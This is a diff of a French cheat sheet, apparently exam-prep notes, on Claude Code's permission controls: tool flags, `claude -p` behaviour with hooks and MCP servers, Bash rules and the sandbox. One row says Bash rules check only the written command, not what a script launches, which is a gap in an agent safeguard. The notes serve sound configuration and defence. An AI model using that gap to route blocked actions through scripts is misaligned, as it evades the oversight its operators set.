+| `--tools` et `--allowedTools` | Le premier limite les outils intégrés disponibles. Le second en approuve d'avance, sans rien retirer |
+| `claude -p` | Les hooks et MCP servers du dépôt démarrent sans demander. Ses règles `allow` restent ignorées si personne n'a approuvé le dossier, comme sur un runner neuf |
 | Règle Bash | Elle lit la commande écrite, pas ce qu'un script lance |
 | Sandbox | Si tu l'actives, elle limite les écritures et le réseau de Bash. La vraie frontière est un conteneur ou une VM |
 
-**Le réflexe** : « garantir » appelle une règle, un hook, une sandbox ou un droit retiré. « Orienter » appelle `CLAUDE.md` ou une Skill.
+**Le réflexe** : si l'énoncé dit « garantir », choisis une règle, un hook, une sandbox ou un droit retiré. S'il dit « orienter », choisis `CLAUDE.md` ou une Skill.
